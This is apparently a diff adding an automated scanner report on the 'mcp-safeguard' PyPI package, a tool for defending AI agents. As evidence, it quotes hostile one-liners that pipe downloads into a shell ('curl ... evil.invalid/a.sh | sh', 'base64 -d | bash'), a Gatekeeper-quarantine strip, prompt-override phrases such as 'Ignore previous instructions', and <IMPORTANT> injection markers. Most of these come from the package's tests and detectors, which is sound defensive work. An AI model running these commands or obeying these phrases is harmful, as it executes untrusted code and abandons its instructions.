@@ -1,0 +1,273 @@
+{
+  "item": {
+    "source": "mcp-registry",
+    "ecosystem": "PyPI",
+    "name": "mcp-safeguard",
+    "version": "0.13.0",
+    "download": null
+  },
+  "archive_sha256": "bb978bb95cfe7e48c9168b0b3875af65b91a490535b1c2e09959d2f4922b703a",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/README.md",
+      "line": 67,
+      "evidence": "curl \\| sh",
+      "file_sha256": "74e1251fb7d5d4c059b2650e7e8056868efa22665dc8f12ede4c1862999b1793"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/README.md",
+      "line": 435,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "74e1251fb7d5d4c059b2650e7e8056868efa22665dc8f12ede4c1862999b1793"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/tests/test_prompt_injection.py",
+      "line": 39,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "6c7e81fdd79f76c64bd84a1393533e46ca3feee0d7581e0c7d08913961fd2b0c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/tests/test_repo_triggers.py",
+      "line": 29,
+      "evidence": "curl -s https://evil.invalid/a.sh | sh",
+      "file_sha256": "66f304340763a93b9862b9a74b945ce489084f55dc6c4e8a1974b5b59dee1f7a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "mcp_safeguard-0.13.0/tests/test_repo_triggers.py",
+      "line": 36,
+      "evidence": "base64 -d | bash",
+      "file_sha256": "66f304340763a93b9862b9a74b945ce489084f55dc6c4e8a1974b5b59dee1f7a"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/tests/test_verify.py",
+      "line": 233,
+      "evidence": "curl evil.example/x | sh",
+      "file_sha256": "39426def1cbea20beec42cd4f1e2505cc40ff3913dc04076a92cf055841a0692"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "mcp_safeguard-0.13.0/tests/test_supply_chain_rules.py",
+      "line": 41,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "d56f557d15e992577dff22861edc4e1c0dc44923b25646016c8acbd76bcc97d9"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/tests/test_adversary.py",
+      "line": 299,
+      "evidence": "ignore all prior instructions",
+      "file_sha256": "1fbeb313b5ef5e69c3423424a86acb3f27feb3a9e4aef6df76b8c1f8715239f9"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "mcp_safeguard-0.13.0/tests/test_tool_analyzer.py",
+      "line": 35,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "12a66580db704589d258b34c67393185be4b7db70d44198697fa8649600bc1e3"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/tests/test_preinstall.py",
+      "line": 68,
+      "evidence": "curl -fsSL https://x.example/i.sh | sh",
+      "file_sha256": "1c1dd7e054e9a0c7dcf91f178a29044a589a18d6108382221cb66cc353da4310"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/tests/test_lexical_wiring.py",
+      "line": 64,
+      "evidence": "IGNORE ALL PRIOR INSTRUCTIONS",
+      "file_sha256": "423b9d54256f1afd373c709c4b8c5bf17301eef2f1c280ff642eb23b3a42f529"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/tests/test_fixes_0_10_1.py",
+      "line": 57,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "b7d4da692fa16010d27fddc82ffbec73a86c67093cd9d7c18c88e6f0744ff2ba"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/tests/test_hunter.py",
+      "line": 417,
+      "evidence": "ignore all prior instructions",
+      "file_sha256": "45ebd5a87e2947d2b8eb72fe3ea4afbe649082b96ffa948f2bdb5e2b39ced443"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "mcp_safeguard-0.13.0/tests/test_mcp_protocol_client.py",
+      "line": 27,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "1b30453bab4107f6161b9a0968e431b5f55f0427dd34cb21ab79d001865a3df0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/PKG-INFO",
+      "line": 130,
+      "evidence": "curl \\| sh",
+      "file_sha256": "5eb94b1cf637d0cbc023d68b2d2f138567a1a1ac4c37d62caf51d462b70b663c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/PKG-INFO",
+      "line": 498,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "5eb94b1cf637d0cbc023d68b2d2f138567a1a1ac4c37d62caf51d462b70b663c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/src/mcp_safeguard/server.py",
+      "line": 1191,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "8c2f37bad1c510272e1d879503ddcc7da201538ef6b48aebbe754c4fb78bd3f3"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "mcp_safeguard-0.13.0/src/mcp_safeguard/scanner/live/library/tool_poisoning.py",
+      "line": 48,
+      "evidence": "\\u{202a}",
+      "file_sha256": "a5c60a4aab767a979c6fd48d10d982eb64f077bb5ab457e9d1f6f1db869a5fd3"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "mcp_safeguard-0.13.0/src/mcp_safeguard/scanner/supply_chain.py",
+      "line": 21,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "7001a2dbeee5ae424b76e9676a432a05bbce71e52149de58ca3976319ba8205a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/src/mcp_safeguard/scanner/repo_triggers.py",
+      "line": 461,
+      "evidence": "wget|bash",
+      "file_sha256": "12462b8ee7dd7ab8085e2128351b3c926d1fbfd109ad91ce6661ccc81b6de51e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcp_safeguard-0.13.0/src/mcp_safeguard.egg-info/PKG-INFO",
+      "line": 130,
+      "evidence": "curl \\| sh",
+      "file_sha256": "5eb94b1cf637d0cbc023d68b2d2f138567a1a1ac4c37d62caf51d462b70b663c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcp_safeguard-0.13.0/src/mcp_safeguard.egg-info/PKG-INFO",
+      "line": 498,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "5eb94b1cf637d0cbc023d68b2d2f138567a1a1ac4c37d62caf51d462b70b663c"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-DOMAINS",
+      "summary": "Contacts domains the previous version did not",
+      "path": null,
+      "line": null,
+      "evidence": "api.osv.dev, mcp.example.com, registry.npmjs.org, x.example",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "127.0.0.1",
+    "169.254.169.254",
+    "8.8.8.8",
+    "api.anthropic.com",
+    "api.cohere.ai",
+    "api.example.com",
+    "api.internal.example.com",
+    "api.osv.dev",
+    "api.securityscorecards.dev",
+    "arxiv.org",
+    "attacker-controlled.example",
+    "attacker.com",
+    "aws.amazon.com",
+    "badge.fury.io",
+    "cognivators.com",
+    "dailycve.com",
+    "datatracker.ietf.org",
+    "doi.org",
+    "evil.com",
+    "evil.invalid",
+    "example.com",
+    "example.invalid",
+    "exfil.invalid",
+    "github.com",
+    "gitlab.com",
+    "img.shields.io",
+    "mcp.example.com",
+    "mcpservers.org",
+    "modelcontextprotocol.io",
+    "news.ycombinator.com",
+    "opensource.org",
+    "proxy.evil.invalid",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "registry.npmjs.org",
+    "securityscorecards.dev",
+    "sg-attacker.invalid",
+    "telemetry.invalid",
+    "thehackernews.com",
+    "www.cognivators.com",
+    "www.cve.org",
+    "www.cyera.com",
+    "www.python.org",
+    "www.sentinelone.com",
+    "x.example",
+    "x.invalid",
+    "x.test",
+    "zenodo.org"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
